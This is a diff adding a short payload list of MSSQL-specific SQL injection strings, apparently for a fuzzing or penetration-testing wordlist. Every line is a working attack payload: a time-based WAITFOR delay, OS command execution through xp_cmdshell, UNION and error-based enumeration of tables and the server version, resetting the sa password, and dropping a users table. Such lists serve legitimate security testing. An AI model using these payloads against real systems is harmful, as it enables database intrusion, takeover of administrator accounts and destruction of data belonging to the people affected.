@@ -1,0 +1,9 @@
+# SQL Injection - MSSQL specific
+'; WAITFOR DELAY '0:0:3'--
+'; EXEC xp_cmdshell('whoami')--
+' UNION SELECT @@version,NULL--
+' UNION SELECT NULL,name FROM sysobjects WHERE xtype='U'--
+' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--
+' AND 1=CONVERT(int,@@version)--
+'; EXEC sp_password NULL,'hacked','sa'--
+' UNION SELECT NULL,NULL; DROP TABLE users--
